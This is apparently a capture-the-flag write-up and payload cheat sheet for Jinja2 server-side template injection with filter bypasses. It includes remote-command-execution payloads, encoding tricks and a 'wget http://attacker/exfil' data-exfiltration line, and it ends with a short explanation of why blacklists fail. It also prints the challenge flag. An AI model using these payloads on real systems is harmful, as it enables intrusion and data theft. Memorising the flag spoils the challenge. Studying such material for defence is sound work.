@@ -1,0 +1,255 @@
+================================================================================
+SST1: Server-Side Template Injection - Payload Variations
+picoCTF 2025 Challenge
+================================================================================
+
+OBJECTIVE:
+Bypass blacklist-based character filtering and achieve code execution through
+Jinja2 Server-Side Template Injection to extract the flag file.
+
+FLAG: picoCTF{sst1_f1lt3r_byp4ss_e39c23ee}
+
+================================================================================
+BASIC SSTI SYNTAX (No Filtering)
+================================================================================
+
+1. Simple Mathematical Expression (Detection):
+{{ 7 * 7 }}
+Expected Output: 49
+
+2. String Concatenation:
+{{ 'hello' + ' ' + 'world' }}
+Expected Output: hello world
+
+3. Access Object Attributes:
+{{ self }}
+Expected Output: Template context object reference
+
+================================================================================
+COMMAND EXECUTION PAYLOADS (Various Bypass Techniques)
+================================================================================
+
+TECHNIQUE 1: Direct __import__ via __builtins__
+────────────────────────────────────────────────
+{{ self.__init__.__globals__.__builtins__.__import__('os').popen('cat /flag').read() }}
+
+Explanation:
+- self                     → Current template context
+- __init__                 → Access to constructor
+- __globals__              → Function's global namespace
+- __builtins__             → Built-in functions module
+- __import__('os')         → Import os module
+- .popen('cat /flag')      → Execute shell command
+- .read()                  → Capture output
+
+Use Case: When basic attribute access is filtered but underscores are allowed
+
+
+TECHNIQUE 2: Using config Object
+──────────────────────────────────
+{{ config.__class__.__init__.__globals__['os'].popen('cat /flag').read() }}
+
+Explanation:
+- config                   → Jinja2 config object
+- __class__                → Object's class
+- __init__.__globals__     → Global namespace of init method
+- ['os']                   → Dictionary-style access (bypasses dot filters)
+- .popen()                 → Execute command
+
+Use Case: When dot notation is blocked but dictionary access is allowed
+
+
+TECHNIQUE 3: Via request.application
+──────────────────────────────────────
+{{ request.application.__globals__.__builtins__.__import__('os').popen('cat /flag').read() }}
+
+Explanation:
+- request                  → Flask/Werkzeug request object
+- .application             → Flask app instance
+- __globals__              → Access to global namespace
+- __builtins__             → Built-in functions
+
+Use Case: When self/config objects are unavailable
+
+
+TECHNIQUE 4: Subclass Enumeration
+──────────────────────────────────
+{{ ''.__class__.__mro__[1].__subclasses__()[396]('cat /flag', shell=True, stdout=-1).communicate() }}
+
+Explanation:
+- ''                       → Empty string object
+- __class__                → str class
+- __mro__[1]               → Method Resolution Order - access object base class
+- __subclasses__()         → List all subclasses
+- [396]                    → Subprocess.Popen class (index varies per Python version)
+- ('cat /flag', shell=True) → Command and execution parameters
+- .communicate()           → Get subprocess output
+
+Use Case: When __import__ is completely blocked
+
+
+TECHNIQUE 5: String Construction with chr()
+─────────────────────────────────────────────
+{{ self[chr(95)+chr(95)+'init'+chr(95)+chr(95)].__globals__.__builtins__.__import__('os').popen('cat /flag').read() }}
+
+Explanation:
+- chr(95)                  → Underscore character (ASCII 95)
+- chr(95)+chr(95)+'init'.. → Construct '__init__' without typing it
+- self[...]                → Dictionary-style access to avoid dot notation
+- Rest: standard __import__ chain
+
+Use Case: When underscore characters are blocked
+
+
+TECHNIQUE 6: Base64 Encoding Bypass
+────────────────────────────────────
+{{ self.__init__.__globals__.__builtins__.__import__('os').popen(__import__('base64').b64decode('Y2F0IC9mbGFn').decode()).read() }}
+
+Encoding: 'cat /flag' → base64 → 'Y2F0IC9mbGFn'
+
+Explanation:
+- Command is base64 encoded: Y2F0IC9mbGFn
+- Decoded at runtime: 'cat /flag'
+- Bypasses simple string matching filters
+
+Use Case: When command keywords are blocked
+
+
+TECHNIQUE 7: Using getattr()
+──────────────────────────────
+{{ self.__init__.__globals__.__builtins__.getattr(__import__('os'), 'popen')('cat /flag').read() }}
+
+Explanation:
+- getattr()                → Access attributes dynamically
+- Avoids direct dot notation (.popen)
+- __builtins__.getattr()   → Use built-in getattr function
+
+Use Case: When dot notation after objects is heavily filtered
+
+
+TECHNIQUE 8: Hex Encoding
+──────────────────────────
+{{ self.__init__.__globals__.__builtins__.__import__('o\x73').popen('\x63at /flag').read() }}
+
+Explanation:
+- \x73                     → 's' in hex
+- \x63                     → 'c' in hex
+- Makes 'os' and 'cat' unrecognizable to pattern matching
+
+Use Case: When keyword filtering via regex patterns
+
+
+================================================================================
+ALTERNATIVE COMMAND VARIATIONS
+================================================================================
+
+Instead of 'cat /flag', try:
+
+- cat /flag              → Direct flag file access
+- ls -la /               → List root directory
+- id                     → Check current user
+- whoami                 → Get current username
+- find / -name flag*     → Search for flag files
+- /bin/sh -c "cat /flag" → Execute via shell
+- python -c "..."        → Python inline code execution
+- wget http://attacker/exfil?data=<output>  → Exfiltrate data
+
+================================================================================
+TESTING PROGRESSION
+================================================================================
+
+Step 1: Detect SSTI
+{{ 7 * 7 }}
+→ If output shows "49", SSTI is confirmed
+
+Step 2: Test Object Access
+{{ self }}
+{{ config }}
+{{ request }}
+→ Determine which objects are accessible
+
+Step 3: Test Function Access
+{{ self.__init__ }}
+{{ self.__class__ }}
+→ Check if attribute traversal works
+
+Step 4: Attempt Import
+{{ self.__init__.__globals__.__builtins__.__import__('os') }}
+→ Verify if __import__ is accessible
+
+Step 5: Execute Command
+{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}
+→ Test basic command execution
+
+Step 6: Flag Extraction
+{{ self.__init__.__globals__.__builtins__.__import__('os').popen('cat /flag').read() }}
+→ Capture the flag
+
+================================================================================
+COMMON FILTERS AND BYPASSES
+================================================================================
+
+FILTER: Underscores (_) blocked
+BYPASS: 
+- Use chr(95) to construct underscore
+- Use dict-style access: self['__init__']
+- Use getattr(): getattr(object, '__init__')
+
+FILTER: Dots (.) blocked
+BYPASS:
+- Use bracket notation: object['attribute']
+- Use __getattribute__(): object.__getattribute__('attr')
+- Build attribute names with chr()
+
+FILTER: Braces {{ }} blocked
+BYPASS:
+- Use alternative template syntax (check engine)
+- Use Jinja2 # for statements: {% set x = __import__('os') %}
+
+FILTER: Quotes blocked
+BYPASS:
+- Use chr() to construct strings
+- Use hex escape sequences: \x63 for 'c'
+- Use string multiplication: 'a'*len
+
+FILTER: 'os' module blocked
+BYPASS:
+- Use __import__('subprocess')
+- Use __import__('commands')
+- Use other execution methods
+
+FILTER: 'popen' blocked
+BYPASS:
+- Use os.system()
+- Use subprocess.Popen()
+- Use commands.getoutput()
+- Use os.execve()
+
+================================================================================
+ANALYSIS SUMMARY
+================================================================================
+
+Why Blacklist Filtering Fails:
+
+1. ENCODING VARIATIONS
+   - Base64, hex, unicode escapes
+   - Can represent any character without using it directly
+
+2. MULTIPLE EQUIVALENT EXPRESSIONS
+   - __getattribute__('__import__') ≈ __import__
+   - os.popen ≈ os.system ≈ subprocess.Popen
+   - Many ways to execute the same command
+
+3. OBJECT INTROSPECTION
+   - Python exposes internal structures (__globals__, __mro__, __subclasses__)
+   - These can't be blocked without disabling core Python functionality
+
+4. CONTEXT-UNAWARE FILTERING
+   - Filter doesn't know WHERE the input will be used
+   - Same characters are safe in strings but dangerous in code
+
+CORRECT MITIGATION: Whitelist + Context-Aware Sanitization + Sandboxing
+
+================================================================================
+Flag: picoCTF{sst1_f1lt3r_byp4ss_e39c23ee}
+================================================================================
